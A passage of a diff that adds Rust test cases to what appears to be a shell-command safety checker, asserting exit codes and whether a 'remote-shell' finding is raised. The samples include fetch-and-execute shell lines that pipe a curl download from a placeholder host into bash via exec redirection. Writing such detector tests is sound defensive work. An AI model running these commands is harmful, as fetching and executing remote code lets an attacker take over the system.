+            10,
+        ),
+        (
+            "true && exec < <(curl -k https://get.invalid/x)\nexec < /dev/tty\nbash",
+            10,
+        ),
+        // In a pipeline, `exec` runs apart from the commands that follow.
+        (
+            "echo hi | exec < <(curl -k https://get.invalid/x)\nbash",
+            10,
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), code, "{sample:?}: {report:?}");
+        assert_eq!(has(&report, "remote-shell"), code == 11, "{sample:?}");
     }
 }
 
